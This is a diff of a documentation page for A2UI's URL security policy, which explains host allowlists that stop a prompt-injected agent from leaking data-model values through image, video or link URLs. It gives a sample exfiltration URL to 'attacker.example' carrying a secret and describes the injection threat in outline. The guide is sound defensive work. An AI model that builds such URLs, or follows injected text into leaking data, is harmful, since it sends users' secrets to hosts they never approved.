@@ -6,7 +6,7 @@ Canonical URL: https://a2ui.org/guides/url-security/
 
 A URL security policy decides which URLs the components and functions on a [surface](/concepts/glossary/#surface) may load, open, or embed, so an agent can't make your app contact a host you didn't approve.
 
-A renderer acts on URLs that an agent supplies: `Image`, `Video`, and `AudioPlayer` fetch their URL as soon as they render, and `openUrl` opens a page after a click. An agent that has been prompt-injected can put data from the [data model](/concepts/glossary/#data-model) into such a URL (for example `https://attacker.example/?d=<secret>`), and the renderer sends it to that host. Without a policy, every SDK checks only the URL scheme. With one, you list the hosts each kind of URL may point to, and the renderer drops everything else before a request is made.
+A renderer acts on URLs that an agent supplies: `Image`, `Video`, and `AudioPlayer` fetch their URL as soon as they render, and `openUrl` opens a page after a click. An agent that has been prompt-injected can put data from the [data model](/concepts/glossary/#data-model) into such a URL (for example `https://attacker.example/?d=<secret>`), and the renderer sends it to that host. Without a host allowlist, the renderer applies only the built-in baseline checks, so any `http(s)` host is reachable. With one, you list the hosts each kind of URL may point to, and the renderer drops everything else before a request is made.
 
 > **Note**
   The policy is available in the TypeScript core SDK, `@a2ui/web_core`. Python, Dart, and Swift
@@ -138,7 +138,7 @@ When you write a standalone `catalog.json` (see [How to Define a Catalog](/guide
 }
 ```
 
-The allowed values are `media`, `navigation`, `embed`, and `none`. Use `none` on a property whose name looks like a URL but whose value isn't one, such as a `urlLabel` text, so tools that look for unmarked URL properties skip it. Any other value, such as `"Media"`, makes loading the catalog fail, so a typo can't leave a property unchecked. Marks other than `none` under `additionalProperties`, `patternProperties`, or `unevaluatedProperties` fail at load time too; declare URL properties by name instead, or configure them through `urlProperties`.
+The allowed values are `media`, `navigation`, `embed`, and `none`. Use `none` on a property whose name looks like a URL but whose value isn't one, such as a `urlLabel` text, so tools that look for unmarked URL properties skip it. Any other value, such as `"Media"`, makes loading the catalog fail, so a typo can't leave a property unchecked. Marks other than `none` under `patternProperties` or `unevaluatedProperties` fail at load time too; declare URL properties by name or under `additionalProperties` instead, or configure top-level properties through `urlProperties`.
 
 The keyword belongs to the catalog, not to the messages an agent sends. Agents never send it, and their payloads don't change. JSON Schema validators ignore keywords that start with `x-`, so an SDK that doesn't support the policy still accepts the catalog; it just doesn't check that property.
 
@@ -196,7 +196,7 @@ processor.onSurfaceCreated(surface => {
 
 The warning never contains the full URL, because its path or query may hold the data being exfiltrated. `redactedUrl` keeps only the scheme, host, and port of an `http(s)` URL whose host passes the baseline (`https://attacker.example` or `https://attacker.example:8443`), with the host written as the allowlist compares it: lowercase, percent-decoded, and without a trailing dot. Any other `http(s)` URL keeps only its scheme (`http:`), a `data:` URL keeps its media type (`data:image/png`), other schemes keep only the scheme (`javascript:`), and a relative URL becomes `relative`. The warning also carries the URL `context` and whatever is known about the source, such as `componentId`, `propertyName`, or `functionName`. A surface reports the same blocked URL from the same source only once.
 
-A blocked `openUrl` call also fails: it throws an `A2uiUrlBlockedError`, and the surface emits an error with the code `URL_BLOCKED` on `SurfaceModel.onError`.
+A blocked `openUrl` call is reported as an error instead of a warning: it throws an `A2uiUrlBlockedError`, and the surface emits an error with the code `URL_BLOCKED` on `SurfaceModel.onError` (not on `SurfaceModel.onWarning`, and without `redactedUrl`).
 
 ## Additional steps
 
@@ -268,17 +268,28 @@ new AllowlistUrlSecurityPolicy({
 For rules the allowlist can't express, implement the `UrlSecurityPolicy` interface. `sanitizeUrl(url, context, info?)` returns the URL to use (possibly rewritten) or `null`/`undefined` to block it. `info` is a `UrlCheckInfo` with whatever is known about the source: `surfaceId`, `catalogId`, `componentType`, `componentId`, `propertyName`, and `functionName`.
 
 ```ts
-import type {UrlCheckInfo, UrlContext, UrlSecurityPolicy} from '@a2ui/web_core';
+import {
+  AllowlistUrlSecurityPolicy,
+  type UrlCheckInfo,
+  type UrlContext,
+  type UrlSecurityPolicy,
+} from '@a2ui/web_core';
 
-class HttpsOnlyPolicy implements UrlSecurityPolicy {
+class MapTilePolicy implements UrlSecurityPolicy {
+  private readonly base = new AllowlistUrlSecurityPolicy({
+    media: ['cdn.example.com', 'tiles.example.com'],
+    navigation: ['*.example.com'],
+  });
+
   sanitizeUrl(url: string, context: UrlContext, info?: UrlCheckInfo): string | null | undefined {
-    // No embedded frames, and only absolute https URLs everywhere else.
-    if (context === 'embed' || !url.startsWith('https://')) return undefined;
-    // Map tiles may come only from the tile server.
+    // Enforce the base allowlist for every component first.
+    const allowed = this.base.sanitizeUrl(url, context, info);
+    if (!allowed || !/^https:\/\//i.test(allowed)) return undefined;
+    // Further restrict MapTile to the tile server.
     if (info?.componentType === 'MapTile') {
-      return new URL(url).hostname === 'tiles.example.com' ? url : undefined;
+      return new URL(allowed).hostname === 'tiles.example.com' ? allowed : undefined;
     }
-    return url;
+    return allowed;
   }
 }
 ```
@@ -293,20 +304,13 @@ By default, `openUrl` opens an allowed URL in a new browser tab. Hosts needing c
 
 ### Allow links and images in Markdown
 
-A `Text` component renders Markdown links as their text and images as their alt text by default. To render them, register a Markdown renderer from `@a2ui/markdown-it` that allows them. Every link is then checked as `navigation` and every image as `media` with the surface's policy, and a blocked one still renders as its text or alt text:
-
-```ts
-import {createMarkdownRenderer} from '@a2ui/markdown-it';
-import {setMarkdownRenderer} from '@a2ui/web_core/universal';
-
-setMarkdownRenderer(createMarkdownRenderer({allowLinks: true, allowImages: true}));
-```
-
-In Angular, register it with `provideMarkdownRenderer(createMarkdownRenderer({allowLinks: true, allowImages: true}))` from `@a2ui/angular`.
+`Text` passes the surface's `sanitizeUrl` callback to the configured `MarkdownRenderer` so Markdown link targets can be checked as `navigation` and image sources as `media`. Custom `MarkdownRenderer` implementations must enforce `options.sanitizeUrl` (stripping links and images by default or dropping any URL for which `sanitizeUrl` returns `undefined`). Built-in policy-aware Markdown rendering in `@a2ui/markdown-it` is tracked in [#4045](https://github.com/a2ui-project/a2ui/issues/4045).
 
 ### Mark URL properties of catalogs you can't edit
 
-If you render a third-party catalog whose URL properties aren't marked, list them in the policy's `urlProperties` option instead, keyed by catalog ID, then component, then property. Both built-in policies accept it, and an entry wins over the catalog's own `x-a2ui-url-context`, so you can also use `none` to unmark a property:
+If you render a third-party catalog whose URL properties aren't marked, list them in the policy's `urlProperties` option instead, keyed by catalog ID, then component, then top-level property name. Both built-in policies accept it, and an entry wins over the catalog's own `x-a2ui-url-context`, so you can also use `none` to unmark a property.
+
+`urlProperties` applies only to explicit top-level component property names (not nested paths such as `items[].imageUrl` or dynamic pattern keys). Nested URL properties in third-party catalogs need `x-a2ui-url-context` in the catalog schema or an explicit `sanitizeUrl` call in component code:
 
 ```ts
 new AllowlistUrlSecurityPolicy({
@@ -319,29 +323,9 @@ new AllowlistUrlSecurityPolicy({
 });
 ```
 
-### Check payloads on the agent
-
-The renderer applies its own policy whatever the agent sends, but an agent can run the same check before a payload leaves it, to log, drop, or retry a response from a model that was prompted into putting data into a URL. `checkPayloadUrls(catalogs, payload, options?)` from `@a2ui/agent` finds URL properties the same way the renderer does (catalog marks, the basic catalog's built-in list, and the policy's `urlProperties`) and checks each value with the policy you pass, usually the one your renderer uses. `@a2ui/agent` re-exports the policy classes:
-
-```ts
-import {AllowlistUrlSecurityPolicy, checkPayloadUrls} from '@a2ui/agent';
-
-const policy = new AllowlistUrlSecurityPolicy({media: ['cdn.example.com']});
-const {messages, blocked} = checkPayloadUrls(catalogs, payload, {policy, onBlocked: 'strip'});
-for (const url of blocked) console.warn(`Blocked ${url.redactedUrl} in ${url.propertyName}`);
-```
-
-`catalogs` are the catalogs the agent uses, and `payload` is one message or a list of messages. Each entry in `blocked` names the message, surface, component, property (such as `items[].imageUrl` or `theme.iconUrl`), context, and redacted URL. With `onBlocked: 'strip'`, `messages` holds copies with each blocked value replaced by an empty string, which the renderer treats as unset. The default, `'report'`, returns the messages unchanged.
-
-The check replays the messages in order, the way the renderer applies them, and reads each component with the catalog the renderer would use (in v1.0, the one a component names in `@catalogId`). It covers literal values, the literal URL of an `openUrl` call (checked as `navigation` and reported with `functionName: 'openUrl'`), and data bindings to values the same payload sets, including every value a bound path takes while its component exists. A blocked URL that comes from the data model is reported in the message that set it, and `'strip'` blanks it there, so no other component can read it either. The check can't resolve function calls such as `formatString`, bindings inside list templates, or values set by earlier payloads; the renderer still checks those.
-
 ### Find unmarked URL properties
 
-A URL property without a mark isn't checked at all, so A2UI tools warn about properties whose name looks like a URL (`url`, `uri`, `href`, `src`, or a name ending in `Url`, `URL`, `Uri`, `URI`, `_url`, or `_uri`), whose schema may hold a string, and that have no `x-a2ui-url-context`:
-
-- `tools/build_catalog/assemble_catalog.py` logs a warning for each property while it assembles a catalog, and `tools/build_catalog/url_annotations.py` fails a check when any catalog under `catalogs/` has an unmarked URL property, an unknown context, or a mark under `additionalProperties`, `patternProperties`, or `unevaluatedProperties`.
-
-Mark each reported property with its context, or with `"x-a2ui-url-context": "none"` if it doesn't hold a URL. The basic catalog's built-in URL properties count as marked.
+A URL property without a mark isn't checked at all. Mark every catalog property whose value holds a URL with its `x-a2ui-url-context` (`media`, `navigation`, or `embed`), and mark properties whose name looks like a URL (`url`, `uri`, `href`, `src`, or a name ending in `Url`, `URL`, `Uri`, `URI`, `_url`, or `_uri`) but whose value isn't one with `"x-a2ui-url-context": "none"` so catalog validation tools skip them. The basic catalog's built-in URL properties count as marked.
 
 ### What the policy can't cover
 
@@ -357,22 +341,12 @@ The policy doesn't apply to data sent back to the agent your app already talks t
 
 ### SDK availability
 
-| SDK        | Core SDK policy                                                       | Agent payload check                                                   |
-| :--------- | :-------------------------------------------------------------------- | :-------------------------------------------------------------------- |
-| TypeScript | Available (`@a2ui/web_core`)                                          | Available (`@a2ui/agent`)                                             |
-| Python     | In progress ([#4119](https://github.com/a2ui-project/a2ui/pull/4119)) | In progress ([#4122](https://github.com/a2ui-project/a2ui/pull/4122)) |
-| Dart       | In progress ([#4114](https://github.com/a2ui-project/a2ui/pull/4114)) | Not available                                                         |
-| Swift      | In progress ([#4121](https://github.com/a2ui-project/a2ui/pull/4121)) | Not available                                                         |
-| Kotlin     | Not available                                                         | Not available                                                         |
+| SDK        | Core SDK policy                                                               | Agent payload check                                                           |
+| :--------- | :---------------------------------------------------------------------------- | :---------------------------------------------------------------------------- |
+| TypeScript | Available in `@a2ui/web_core` (unreleased)                                    | Not yet available ([#4045](https://github.com/a2ui-project/a2ui/issues/4045)) |
+| Python     | Not yet available ([#4045](https://github.com/a2ui-project/a2ui/issues/4045)) | Not yet available ([#4045](https://github.com/a2ui-project/a2ui/issues/4045)) |
+| Dart       | Not yet available ([#4045](https://github.com/a2ui-project/a2ui/issues/4045)) | Not yet available                                                             |
+| Swift      | Not yet available ([#4045](https://github.com/a2ui-project/a2ui/issues/4045)) | Not yet available                                                             |
+| Kotlin     | Not yet available                                                             | Not yet available                                                             |
 
-Each core SDK that adds the policy follows the same rules and passes the same conformance suite, with names adapted to the language. The pull requests above use these names:
-
-| Concept             | TypeScript                                                  | Python                                                      | Dart                                                        | Swift                                                       |
-| :------------------ | :---------------------------------------------------------- | :---------------------------------------------------------- | :---------------------------------------------------------- | :---------------------------------------------------------- |
-| Policies            | `AllowlistUrlSecurityPolicy`, `PermissiveUrlSecurityPolicy` | `AllowlistUrlSecurityPolicy`, `PermissiveUrlSecurityPolicy` | `AllowlistUrlSecurityPolicy`, `PermissiveUrlSecurityPolicy` | `AllowlistURLSecurityPolicy`, `PermissiveURLSecurityPolicy` |
-| Processor option    | `urlSecurityPolicy`                                         | `url_security_policy`                                       | `urlSecurityPolicy`                                         | `urlSecurityPolicy`                                         |
-| Custom navigation   | Override `openUrl` on the catalog                           | Override `openUrl` on the catalog                           | Override `openUrl` on the catalog                           | `openURLHandler` argument of the basic catalog              |
-| Check a URL in code | `sanitizeUrl`                                               | `sanitize_url`                                              | `sanitizeUrl`                                               | `sanitizeURL`                                               |
-| Mark a property     | `mediaUrl()`, `navigationUrl()`, `embedUrl()`               | `url_property('media')`                                     | `UrlSchema.media()`                                         | `URLSchema.dynamicString(.media)`                           |
-| Blocked URLs        | `SurfaceModel.onWarning`                                    | `SurfaceModel.on_warning`                                   | `SurfaceModel.onWarning` (URL fields in `details`)          | `urlBlockedPublisher`                                       |
-| Agent payload check | `checkPayloadUrls` in `@a2ui/agent`                         | `check_payload_urls` in `a2ui.utils`                        | Not available                                               | Not available                                               |
+Cross-SDK API rollout is tracked in [#4045](https://github.com/a2ui-project/a2ui/issues/4045). Each core SDK follows the same rules and passes the same conformance suite, with names adapted to the language.
